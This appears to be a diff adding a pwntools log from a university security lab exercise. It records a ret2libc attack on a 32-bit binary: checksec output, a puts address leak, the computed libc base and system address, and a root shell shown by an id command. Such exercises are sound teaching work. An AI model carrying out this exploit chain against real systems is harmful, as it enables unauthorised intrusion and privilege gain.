@@ -1,0 +1,29 @@
+[*] '/Users/joypan/Downloads/研究生/教务/软件与系统安全/实验二/lab2a/2A/build/ret2libc3'
+    Arch:       i386-32-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x8048000)
+    Stripped:   No
+    Debuginfo:  Yes
+[*] Loaded 10 cached gadgets for '/Users/joypan/Downloads/研究生/教务/软件与系统安全/实验二/lab2a/2A/build/ret2libc3'
+[*] '/Users/joypan/Downloads/研究生/教务/软件与系统安全/实验二/lab2a/2A/libc/libc.so.6'
+    Arch:       i386-32-little
+    RELRO:      Partial RELRO
+    Stack:      Canary found
+    NX:         NX enabled
+    PIE:        PIE enabled
+    SHSTK:      Enabled
+    IBT:        Enabled
+[*] puts@plt      = 0x8049050
+[*] puts@got      = 0x804c010
+[*] vuln()        = 0x80491a6
+[x] Starting local process '/usr/local/bin/docker'
+[+] Starting local process '/usr/local/bin/docker': pid 84491
+[+] leak puts     = 0x408a2c40
+[+] libc base     = 0x40835000
+[+] system        = 0x40876780
+PWNED_RET2LIBC3
+uid=0(root) gid=0(root) groups=0(root)
+
+[*] Process '/usr/local/bin/docker' stopped with exit code 0 (pid 84491)
